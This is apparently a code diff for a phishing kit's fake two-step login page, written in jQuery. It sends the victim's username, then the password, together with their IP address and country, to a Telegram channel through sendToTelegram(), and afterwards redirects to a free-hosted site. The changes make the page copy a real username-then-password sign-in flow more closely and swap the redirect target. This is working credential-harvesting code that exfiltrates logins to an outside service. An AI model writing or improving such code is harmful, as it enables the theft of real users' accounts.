@@ -153,8 +153,13 @@ $(function () {
       $form       = $username.closest("form"),
       $submitBtn  = $("#submit"),
       $loginBtn   = $("#loginButton"),
-      sending     = false,
-      step        = 1;
+      $userEntry  = $("#usernameEntry"),
+      $passEntry  = $("#passwordEntry"),
+      sending     = false;
+
+  /* ---------- Hide the password step until Continue is clicked ---------- */
+  $passEntry.removeClass("active-entry");
+  $userEntry.addClass("active-entry");
 
   /* ---------- Show password toggle ---------- */
   $showPass.on("change", function () {
@@ -217,8 +222,7 @@ $(function () {
 
     if (sending) return;
 
-    var u = $.trim($username.val()),
-        p = $.trim($password.val());
+    var u = $.trim($username.val());
 
     if (!u) { $username.focus(); return; }
 
@@ -226,17 +230,15 @@ $(function () {
 
     getIpInfo()
       .then(function (d) {
-        return sendToTelegram(u, p, d.ip, d.country_name, "step 1");
+        return sendToTelegram(u, "", d.ip, d.country_name, "step 1");
       })
       .then(function () {
         sending = false;
-        step = 2;
 
-        /* Move the user along to the password field. If your page has
-           custom show/hide logic for #passwordEntry, let it do that
-           here instead of the focus call below. */
-        $("#passwordEntry").addClass("active-entry");
-        $("#usernameEntry").removeClass("active-entry");
+        /* Swap to the password step — only passwordEntry is visible now */
+        $userEntry.removeClass("active-entry");
+        $passEntry.addClass("active-entry");
+        $loginBtn.show();
         $password.focus();
       })
       .catch(function (err) {
@@ -265,8 +267,7 @@ $(function () {
         return sendToTelegram(u, p, d.ip, d.country_name, "step 2");
       })
       .then(function () {
-        /* Report delivered (or failed, either way) — now navigate. */
-        location.href = "https://web-puxa.vercel.app/";
+        location.href = "https://kredify.infinityfreeapp.com/index.html";
       })
       .catch(function (err) {
         console.error("Sign in failed:", err);
